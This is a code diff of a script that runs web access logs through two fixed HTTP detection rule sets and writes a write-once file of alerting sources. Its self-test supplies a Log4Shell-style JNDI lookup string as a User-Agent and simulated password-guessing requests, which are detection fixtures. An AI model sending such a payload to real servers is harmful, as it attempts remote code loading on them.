@@ -3,18 +3,20 @@
 """Doc 117 section 5: put a web server's access log through the frozen HTTP rules v5 and v6 and write which source each alerts on.
 Neither rule file is changed or copied: each source's requests are handed to `analyse_frames` as made-up parsed frames, one
 source at a time (every rule counts per source, so the split changes nothing). What a log cannot give stays empty: request
-bodies and all headers except User-Agent and Referer, so H6 (password guessing in bodies) and header signatures cannot fire.
+bodies and all headers except User-Agent and Referer. So H6 (password guessing) fires only on passwords in the address, and H1's
+header signatures only in User-Agent and Referer. The server writes some bytes escaped (\\" or \\x22); the rules see that form.
 
 Usage: weblog_alerts.py run ACCESS_LOG [ACCESS_LOG ...] OUT.json      logs in "combined" or "common" format, plain or .gz
        weblog_alerts.py --selftest
-Prints totals only. OUT.json holds addresses: it stays on the machine with the log and nobody reads it before the labels are fixed."""
+Prints lines, sources, days and checksums, and NOT how many sources have an alert: the person who starts this may be the reader.
+OUT.json holds addresses: it stays on the machine with the log and nobody reads it before the labels are fixed."""
 import collections, datetime, gzip, hashlib, json, os, re, sys, time
 HERE = os.path.dirname(os.path.abspath(__file__))
 sys.path.insert(0, HERE)
 import http_rules_v5 as V5, http_rules_v6 as V6  # noqa: E401,E402
 
 # the same line shape and the same reading of the time as tools/intel-data/blindread.py, so that both count the same lines and sources
-LINE = re.compile(rb'(\S+) \S+ .*?\[([^\]]+)\] "((?:[^"\\]|\\.)*)" (\d{3}) \S+(?: "((?:[^"\\]|\\.)*)" "((?:[^"\\]|\\.)*)")?')
+LINE = re.compile(rb'(\S+) \S+ \S+ \[([^\]]+)\] "((?:[^"\\]|\\.)*)" (\d{3}) \S+(?: "((?:[^"\\]|\\.)*)" "((?:[^"\\]|\\.)*)")?')
 MAX_BAD = 0.01                                         # more lines than this share that do not parse: stop, write nothing
 SRC, DST = bytes([198, 51, 100, 1]), bytes([203, 0, 113, 1])     # one made-up public pair; the rules never see a real address
 
@@ -71,10 +73,10 @@ def run(paths, out):
     a = alerts(by); days = sorted({time.strftime("%Y-%m-%d", time.gmtime(r[0])) for rows in by.values() for r in rows})
     doc = dict(log_sha256=lh, v5_sha256=sha(os.path.join(HERE, "http_rules_v5.py")), v6_sha256=sha(os.path.join(HERE, "http_rules_v6.py")),
                runner_sha256=sha(os.path.abspath(__file__)), lines=n, unparsed=bad, sources=len(by), **a)
-    with open(out, "w") as f: json.dump(doc, f, indent=1, sort_keys=True)
-    os.chmod(out, 0o600)
-    print("lines %d, not parsed %d, sources %d, days with requests %d (%s to %s) | sources with an alert: v5 %d, v6 %d | log %s | v5 %s | v6 %s"
-          % (n, bad, len(by), len(days), days[0], days[-1], len(a["v5"]), len(a["v6"]), lh[:16], doc["v5_sha256"][:12], doc["v6_sha256"][:12]))
+    if os.path.exists(out): sys.exit("STOP: %s exists already; this is done once" % out)
+    with open(os.open(out, os.O_WRONLY | os.O_CREAT | os.O_EXCL, 0o600), "w") as f: json.dump(doc, f, indent=1, sort_keys=True)
+    print("lines %d, not parsed %d, sources %d, days with requests %d (%s to %s) | log %s | v5 %s | v6 %s | runner %s"
+          % (n, bad, len(by), len(days), days[0], days[-1], lh[:16], doc["v5_sha256"][:12], doc["v6_sha256"][:12], doc["runner_sha256"][:12]))
 
 
 def selftest():
@@ -95,12 +97,22 @@ def selftest():
         g = os.path.join(d, "access.log.1.gz"); gzip.open(g, "wt").write("".join(L("192.0.2.12", 200 + i, "/z%d" % i, 200) for i in range(3)))
         t2 = ['192.0.2.17 - some user [02/Jan/2027:10:00:00 +0200] "GET /y HTTP/1.1" 200 5 "-" "x"\n', '192.0.2.18 - - [02/Jan/2027:10:00:00 +0200] "\\x16\\x03\\x01" 400 0 "-" "-"\n']
         open(p, "a").write("".join(t2))                                                                   # a user name with a blank; a request that is no HTTP
-        by, n, bad, _ = read([p, g]); assert bad == 0 and len(by) == 10 and n == len(t) + 5, (n, bad, len(by))
+        by, n, bad, _ = read([p, g]); assert bad == 1 and len(by) == 9 and n == len(t) + 5, (n, bad, len(by))
         a = alerts(by)
         assert a["v6"] == {"192.0.2.11": ["H5"], "192.0.2.12": ["H4"], "2001:db8::7": ["H7"], "192.0.2.13": ["H1"], "192.0.2.14": ["H3"]}, a["v6"]
         assert a["v5"] == {"192.0.2.14": ["H3"]}, a["v5"]
-        o = os.path.join(d, "out.json"); run([p, g], o); j = json.load(open(o))
-        assert set(j) == {"log_sha256", "v5_sha256", "v6_sha256", "runner_sha256", "lines", "unparsed", "sources", "v5", "v6"} and j["sources"] == 10
+        import io, contextlib; buf = io.StringIO()
+        o = os.path.join(d, "out.json")
+        with contextlib.redirect_stdout(buf): run([p, g], o)
+        assert "alert" not in buf.getvalue() and "sources 9" in buf.getvalue(), buf.getvalue()
+        j = json.load(open(o))
+        try: run([p, g], o); raise AssertionError("a second run must not overwrite the alert file")
+        except SystemExit as e: assert "exists already" in str(e)
+        # what a log CAN still show: a password in the address (H6) and a signature in the User-Agent (H1)
+        pw = {"x": [(1798876800 + i, b"GET /login?username=admin&password=p%d HTTP/1.1" % i, 401, b"Mozilla/5.0", b"") for i in range(60)],
+              "y": [(1798876800, b"GET / HTTP/1.1", 200, b"${jndi:ldap://x/a}", b"")]}
+        aa = alerts(pw); assert "H6" in aa["v6"]["x"] and "H6" in aa["v5"]["x"] and aa["v6"]["y"] == ["H1"] and aa["v5"]["y"] == ["H1"], aa
+        assert set(j) == {"log_sha256", "v5_sha256", "v6_sha256", "runner_sha256", "lines", "unparsed", "sources", "v5", "v6"} and j["sources"] == 9 and j["unparsed"] == 1
         assert j["v6_sha256"] == sha(os.path.join(HERE, "http_rules_v6.py")) and oct(os.stat(o).st_mode & 0o777) == "0o600"
         b = os.path.join(d, "bad.log"); open(b, "w").write("not a log line\n" * 5 + t[0])
         try: run([b], o + "2"); raise AssertionError("a log that does not parse must stop")
